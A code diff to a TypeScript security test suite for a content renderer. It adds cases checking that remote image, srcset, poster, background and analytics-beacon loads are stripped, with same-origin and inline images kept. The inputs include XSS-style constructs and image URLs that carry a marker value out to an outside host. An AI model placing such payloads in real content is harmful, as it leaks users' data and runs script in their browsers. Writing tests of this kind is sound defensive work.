@@ -45,13 +45,25 @@ const CONSTRUCTS: [string, string][] = [
   ['img data svg', '<img src="data:image/svg+xml,<svg onload=alert(1)>">'],
 ]
 
-// Rows that load from another host when shown. Whether the browser fetches them is the Content
-// Security Policy's decision, so these rows record what survives instead of failing.
 const REMOTE_LOADS: [string, string][] = [
   ['markdown remote image', '![x](https://example.invalid/p?d=QUOKKA)'],
   ['img remote', '<img src="https://example.invalid/p?d=QUOKKA">'],
+  ['img analytics collect', '<img src="https://region1.google-analytics.com/g/collect?tid=G-ABC123DEF4&ep.d=QUOKKA">'],
+  ['img protocol-relative', '<img src="//example.invalid/p?d=QUOKKA">'],
   ['img srcset remote', '<img srcset="https://example.invalid/p 1x">'],
+  ['img srcset relative', '<img srcset="/p.png 1x">'],
+  ['table background', '<table background="https://example.invalid/p?d=QUOKKA"><tr><td background="https://example.invalid/q">x</td></tr></table>'],
+  ['picture source srcset', '<picture><source srcset="https://example.invalid/p 1x"></picture>'],
+  ['video poster and src', '<video poster="https://example.invalid/p" src="https://example.invalid/v"></video>'],
+  ['input image', '<input type="image" src="https://example.invalid/p">'],
 ]
+
+const loadedAddressesOf = (html: string): string[] =>
+  parseMarkup(html).flatMap(element =>
+    ['src', 'srcset', 'poster', 'background']
+      .filter(name => element.hasAttribute(name))
+      .map(name => `${element.localName} ${name}=${element.getAttribute(name)}`),
+  )
 
 const problemsOf = (html: string): string[] => markupProblems(parseMarkup(html))
 
@@ -68,6 +80,20 @@ describe('renderContent security', () => {
       expect(elements.find(element => element.localName === 'a')?.getAttribute('href')).toBe('https://example.com/method')
       expect(elements.find(element => element.localName === 'img')?.getAttribute('src')).toBe('/chart.png')
     })
+
+    it.each(REMOTE_LOADS)('keeps no remote address from %s', (_, input) => {
+      expect(loadedAddressesOf(render(input))).toEqual([])
+    })
+
+    it('keeps an image of the page itself given in full, and an inline picture', () => {
+      const ownImage = `${window.location.origin}/chart.png`
+      const inlinePicture = 'data:image/png;base64,iVBORw0KGgo='
+
+      expect(loadedAddressesOf(render(`<img src="${ownImage}"><img src="${inlinePicture}">`))).toEqual([
+        `img src=${ownImage}`,
+        `img src=${inlinePicture}`,
+      ])
+    })
   })
 
   it.each(RENDERERS)('%s keeps a style that only lays out, as written', (_, render) => {
@@ -79,18 +105,6 @@ describe('renderContent security', () => {
   it.each(CONSTRUCTS)('sanitizeHtml gives the same output for %s when it runs twice', (_, input) => {
     const once = sanitizeHtml(input)
     expect(sanitizeHtml(once)).toBe(once)
-  })
-
-  it('records what each remote load leaves, for the Content Security Policy to decide', () => {
-    const left = REMOTE_LOADS.flatMap(([name, input]) =>
-      RENDERERS.map(([renderer, render]) => {
-        const loads = parseMarkup(render(input))
-          .filter(element => element.localName === 'img')
-          .map(element => `src=${element.getAttribute('src') ?? ''} srcset=${element.getAttribute('srcset') ?? ''}`)
-        return `${name} through ${renderer}: ${loads.length ? loads.join('; ') : 'no image'}`
-      }),
-    )
-    console.info(left.join('\n'))
   })
 
   it('records what happens to invisible characters', () => {
